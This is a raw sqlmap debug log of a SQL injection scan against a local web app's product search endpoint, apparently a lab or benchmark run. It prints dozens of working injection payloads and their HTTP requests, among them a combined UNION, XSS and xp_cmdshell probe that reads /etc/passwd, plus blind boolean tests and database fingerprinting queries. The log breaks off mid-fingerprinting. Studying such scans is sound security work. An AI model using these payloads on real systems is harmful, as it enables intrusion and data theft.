@@ -1,0 +1,2372 @@
+        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.10.8#stable}
+|_ -| . [,]     | .'| . |
+|___|_  [']_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:54:56 /2026-11-18/
+
+[09:54:56] [DEBUG] cleaning up configuration parameters
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[09:54:56] [DEBUG] setting the HTTP timeout
+[09:54:56] [DEBUG] setting the HTTP User-Agent header
+[09:54:56] [DEBUG] creating HTTP requests opener object
+[09:54:56] [DEBUG] initializing the knowledge base
+[09:54:56] [DEBUG] setting the HTTP Referer header to the target URL
+[1/1] URL:
+GET http://127.0.0.1:3000/rest/products/search?q=apple
+do you want to test this URL? [Y/n/q]
+> Y
+[09:54:56] [DEBUG] used the default behavior, running in batch mode
+[09:54:56] [INFO] testing URL 'http://127.0.0.1:3000/rest/products/search?q=apple'
+[09:54:56] [INFO] using '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0954am.csv' as the CSV results file in multiple targets mode
+[09:54:56] [INFO] testing connection to the target URL
+[09:54:56] [TRAFFIC OUT] HTTP request [#1]:
+GET /rest/products/search?q=apple HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:56] [DEBUG] declared web page charset 'utf-8'
+[09:54:56] [INFO] checking if the target is protected by some kind of WAF/IPS
+[09:54:56] [PAYLOAD] 1041 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert("XSS")</script>',table_name FROM information_schema.tables WHERE 2>1--/**/; EXEC xp_cmdshell('cat ../../../etc/passwd')#
+[09:54:56] [TRAFFIC OUT] HTTP request [#2]:
+GET /rest/products/search?q=apple&WIvA=1041%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [INFO] testing if the target URL content is stable
+[09:54:57] [TRAFFIC OUT] HTTP request [#3]:
+GET /rest/products/search?q=apple HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [INFO] target URL content is stable
+[09:54:57] [PAYLOAD] apple"(.('.,.,,
+[09:54:57] [TRAFFIC OUT] HTTP request [#4]:
+GET /rest/products/search?q=apple%22%28.%28%27.%2C.%2C%2C HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be injectable
+[09:54:57] [PAYLOAD] apple'ZxqStn<'">)IDSIoK
+[09:54:57] [TRAFFIC OUT] HTTP request [#5]:
+GET /rest/products/search?q=apple%27ZxqStn%3C%27%22%3E%29IDSIoK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [INFO] testing for SQL injection on GET parameter 'q'
+[09:54:57] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:54:57] [PAYLOAD] apple' AND 9667=4732-- gBlT
+[09:54:57] [TRAFFIC OUT] HTTP request [#6]:
+GET /rest/products/search?q=apple%27%20AND%209667%3D4732--%20gBlT HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [PAYLOAD] apple' AND 2728=2728-- cxbQ
+[09:54:57] [TRAFFIC OUT] HTTP request [#7]:
+GET /rest/products/search?q=apple%27%20AND%202728%3D2728--%20cxbQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [PAYLOAD] apple') AND 1708=5452 AND ('sicd'='sicd
+[09:54:57] [TRAFFIC OUT] HTTP request [#8]:
+GET /rest/products/search?q=apple%27%29%20AND%201708%3D5452%20AND%20%28%27sicd%27%3D%27sicd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:57] [PAYLOAD] apple') AND 2728=2728 AND ('pRgp'='pRgp
+[09:54:57] [TRAFFIC OUT] HTTP request [#9]:
+GET /rest/products/search?q=apple%27%29%20AND%202728%3D2728%20AND%20%28%27pRgp%27%3D%27pRgp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [PAYLOAD] apple')) AND 3905=5518 AND (('nSzL'='nSzL
+[09:54:57] [TRAFFIC OUT] HTTP request [#10]:
+GET /rest/products/search?q=apple%27%29%29%20AND%203905%3D5518%20AND%20%28%28%27nSzL%27%3D%27nSzL HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:57] [PAYLOAD] apple')) AND 2728=2728 AND (('Qtxp'='Qtxp
+[09:54:57] [TRAFFIC OUT] HTTP request [#11]:
+GET /rest/products/search?q=apple%27%29%29%20AND%202728%3D2728%20AND%20%28%28%27Qtxp%27%3D%27Qtxp HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [PAYLOAD] apple'))) AND 7724=3271 AND ((('blWR'='blWR
+[09:54:57] [TRAFFIC OUT] HTTP request [#12]:
+GET /rest/products/search?q=apple%27%29%29%29%20AND%207724%3D3271%20AND%20%28%28%28%27blWR%27%3D%27blWR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [PAYLOAD] apple'))) AND 2728=2728 AND ((('StRM'='StRM
+[09:54:57] [TRAFFIC OUT] HTTP request [#13]:
+GET /rest/products/search?q=apple%27%29%29%29%20AND%202728%3D2728%20AND%20%28%28%28%27StRM%27%3D%27StRM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:57] [PAYLOAD] apple' AND 2901=7884 AND 'CEGD'='CEGD
+[09:54:57] [TRAFFIC OUT] HTTP request [#14]:
+GET /rest/products/search?q=apple%27%20AND%202901%3D7884%20AND%20%27CEGD%27%3D%27CEGD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:57] [PAYLOAD] apple' AND 2728=2728 AND 'KXKG'='KXKG
+[09:54:57] [TRAFFIC OUT] HTTP request [#15]:
+GET /rest/products/search?q=apple%27%20AND%202728%3D2728%20AND%20%27KXKG%27%3D%27KXKG HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:57] [PAYLOAD] apple') AND 1559=7827 AND ('XeGD' LIKE 'XeGD
+[09:54:57] [TRAFFIC OUT] HTTP request [#16]:
+GET /rest/products/search?q=apple%27%29%20AND%201559%3D7827%20AND%20%28%27XeGD%27%20LIKE%20%27XeGD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:58] [PAYLOAD] apple') AND 2728=2728 AND ('gGaZ' LIKE 'gGaZ
+[09:54:58] [TRAFFIC OUT] HTTP request [#17]:
+GET /rest/products/search?q=apple%27%29%20AND%202728%3D2728%20AND%20%28%27gGaZ%27%20LIKE%20%27gGaZ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [PAYLOAD] apple')) AND 2564=6780 AND (('vqvc' LIKE 'vqvc
+[09:54:58] [TRAFFIC OUT] HTTP request [#18]:
+GET /rest/products/search?q=apple%27%29%29%20AND%202564%3D6780%20AND%20%28%28%27vqvc%27%20LIKE%20%27vqvc HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:58] [PAYLOAD] apple')) AND 2728=2728 AND (('feVi' LIKE 'feVi
+[09:54:58] [TRAFFIC OUT] HTTP request [#19]:
+GET /rest/products/search?q=apple%27%29%29%20AND%202728%3D2728%20AND%20%28%28%27feVi%27%20LIKE%20%27feVi HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [PAYLOAD] apple%' AND 6097=8797 AND 'tTCa%'='tTCa
+[09:54:58] [TRAFFIC OUT] HTTP request [#20]:
+GET /rest/products/search?q=apple%25%27%20AND%206097%3D8797%20AND%20%27tTCa%25%27%3D%27tTCa HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] setting match ratio for current parameter to 0.025
+[09:54:58] [PAYLOAD] apple%' AND 2728=2728 AND 'Jqjf%'='Jqjf
+[09:54:58] [TRAFFIC OUT] HTTP request [#21]:
+GET /rest/products/search?q=apple%25%27%20AND%202728%3D2728%20AND%20%27Jqjf%25%27%3D%27Jqjf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [PAYLOAD] apple%' AND 7654=4268 AND 'esDn%'='esDn
+[09:54:58] [TRAFFIC OUT] HTTP request [#22]:
+GET /rest/products/search?q=apple%25%27%20AND%207654%3D4268%20AND%20%27esDn%25%27%3D%27esDn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] adjusting match ratio for current parameter to 0.494
+[09:54:58] [INFO] GET parameter 'q' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable 
+[09:54:58] [PAYLOAD] apple%' AND (SELECT CVAR(NULL) FROM MSysAccessObjects) IS NULL AND 'RDox%'='RDox
+[09:54:58] [TRAFFIC OUT] HTTP request [#23]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20CVAR%28NULL%29%20FROM%20MSysAccessObjects%29%20IS%20NULL%20AND%20%27RDox%25%27%3D%27RDox HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT TDESENCRYPT(NULL,NULL)) IS NULL AND 'Jznt%'='Jznt
+[09:54:58] [TRAFFIC OUT] HTTP request [#24]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20TDESENCRYPT%28NULL%2CNULL%29%29%20IS%20NULL%20AND%20%27Jznt%25%27%3D%27Jznt HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT %EXACT(NULL)) IS NULL AND 'NtyP%'='NtyP
+[09:54:58] [TRAFFIC OUT] HTTP request [#25]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20%25EXACT%28NULL%29%29%20IS%20NULL%20AND%20%27NtyP%25%27%3D%27NtyP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT halfMD5(NULL)) IS NULL AND 'StPk%'='StPk
+[09:54:58] [TRAFFIC OUT] HTTP request [#26]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20halfMD5%28NULL%29%29%20IS%20NULL%20AND%20%27StPk%25%27%3D%27StPk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT GEN_RANDOM_TEXT_UUID()~NULL) IS NULL AND 'LmgC%'='LmgC
+[09:54:58] [TRAFFIC OUT] HTTP request [#27]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20GEN_RANDOM_TEXT_UUID%28%29~NULL%29%20IS%20NULL%20AND%20%27LmgC%25%27%3D%27LmgC HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT (NULL SETEQ NULL)) IS NULL AND 'qjWP%'='qjWP
+[09:54:58] [TRAFFIC OUT] HTTP request [#28]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20%28NULL%20SETEQ%20NULL%29%29%20IS%20NULL%20AND%20%27qjWP%25%27%3D%27qjWP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT MULTIPLY_ALT(NULL,NULL) FROM SYSIBM.SYSDUMMY1) IS NULL AND 'kBFr%'='kBFr
+[09:54:58] [TRAFFIC OUT] HTTP request [#29]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20MULTIPLY_ALT%28NULL%2CNULL%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL%20AND%20%27kBFr%25%27%3D%27kBFr HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT NULLIF(USER,SESSION_USER) FROM SYSIBM.SYSDUMMY1) IS NULL AND 'nLFg%'='nLFg
+[09:54:58] [TRAFFIC OUT] HTTP request [#30]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20NULLIF%28USER%2CSESSION_USER%29%20FROM%20SYSIBM.SYSDUMMY1%29%20IS%20NULL%20AND%20%27nLFg%25%27%3D%27nLFg HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT NULLIFZERO(hashcode(NULL))) IS NULL AND 'GwLI%'='GwLI
+[09:54:58] [TRAFFIC OUT] HTTP request [#31]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20NULLIFZERO%28hashcode%28NULL%29%29%29%20IS%20NULL%20AND%20%27GwLI%25%27%3D%27GwLI HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT 'WOyq' FROM RDB$DATABASE)='WOyq' AND 'vglY%'='vglY
+[09:54:58] [TRAFFIC OUT] HTTP request [#32]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20%27WOyq%27%20FROM%20RDB%24DATABASE%29%3D%27WOyq%27%20AND%20%27vglY%25%27%3D%27vglY HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT 'KNuT' FROM INFORMATION_SCHEMA.IO_STATISTICS)='KNuT' AND 'LViV%'='LViV
+[09:54:58] [TRAFFIC OUT] HTTP request [#33]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20%27KNuT%27%20FROM%20INFORMATION_SCHEMA.IO_STATISTICS%29%3D%27KNuT%27%20AND%20%27LViV%25%27%3D%27LViV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT STRINGTOUTF8(NULL)) IS NULL AND 'WKfM%'='WKfM
+[09:54:58] [TRAFFIC OUT] HTTP request [#34]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20STRINGTOUTF8%28NULL%29%29%20IS%20NULL%20AND%20%27WKfM%25%27%3D%27WKfM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT MAP(NULL,NULL,NULL,NULL,NULL) FROM DUMMY) IS NULL AND 'Ynrq%'='Ynrq
+[09:54:58] [TRAFFIC OUT] HTTP request [#35]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20MAP%28NULL%2CNULL%2CNULL%2CNULL%2CNULL%29%20FROM%20DUMMY%29%20IS%20NULL%20AND%20%27Ynrq%25%27%3D%27Ynrq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT CHAR(65)||CHAR(122)||CHAR(78)||CHAR(90) FROM INFORMATION_SCHEMA.SYSTEM_USERS)='AzNZ' AND 'rfmc%'='rfmc
+[09:54:58] [TRAFFIC OUT] HTTP request [#36]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20CHAR%2865%29%7C%7CCHAR%28122%29%7C%7CCHAR%2878%29%7C%7CCHAR%2890%29%20FROM%20INFORMATION_SCHEMA.SYSTEM_USERS%29%3D%27AzNZ%27%20AND%20%27rfmc%25%27%3D%27rfmc HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT 'ojdN' FROM SYSMASTER:SYSDUAL)='ojdN' AND 'eQGI%'='eQGI
+[09:54:58] [TRAFFIC OUT] HTTP request [#37]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20%27ojdN%27%20FROM%20SYSMASTER%3ASYSDUAL%29%3D%27ojdN%27%20AND%20%27eQGI%25%27%3D%27eQGI HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT ALPHA(NULL) FROM DUAL) IS NULL AND 'GSYB%'='GSYB
+[09:54:58] [TRAFFIC OUT] HTTP request [#38]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20ALPHA%28NULL%29%20FROM%20DUAL%29%20IS%20NULL%20AND%20%27GSYB%25%27%3D%27GSYB HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT TONUMBER(NULL)) IS NULL AND 'gyrm%'='gyrm
+[09:54:58] [TRAFFIC OUT] HTTP request [#39]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20TONUMBER%28NULL%29%29%20IS%20NULL%20AND%20%27gyrm%25%27%3D%27gyrm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT ASCII_CHAR(256) FROM SYSTEM.ONEROW) IS NULL AND 'Zifh%'='Zifh
+[09:54:58] [TRAFFIC OUT] HTTP request [#40]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20ASCII_CHAR%28256%29%20FROM%20SYSTEM.ONEROW%29%20IS%20NULL%20AND%20%27Zifh%25%27%3D%27Zifh HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT CODE(NULL)) IS NULL AND 'zSZd%'='zSZd
+[09:54:58] [TRAFFIC OUT] HTTP request [#41]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20CODE%28NULL%29%29%20IS%20NULL%20AND%20%27zSZd%25%27%3D%27zSZd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[09:54:58] [PAYLOAD] apple%' AND (SELECT PARSENAME(NULL,NULL)) IS NULL AND 'TLBj%'='TLBj
+[09:54:58] [TRAFFIC OUT] HTTP request [#42]:
+GET /rest/products/search?q=apple%25%27%20AND%20%28SELECT%20PARSENAME%28NULL%2CNULL%29%29%20IS%20NULL%20AND%20%27TLBj%25%27%3D%27TLBj HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:3000/rest/products/search
+Host: 127.0.0.1:3000
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:54:58] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
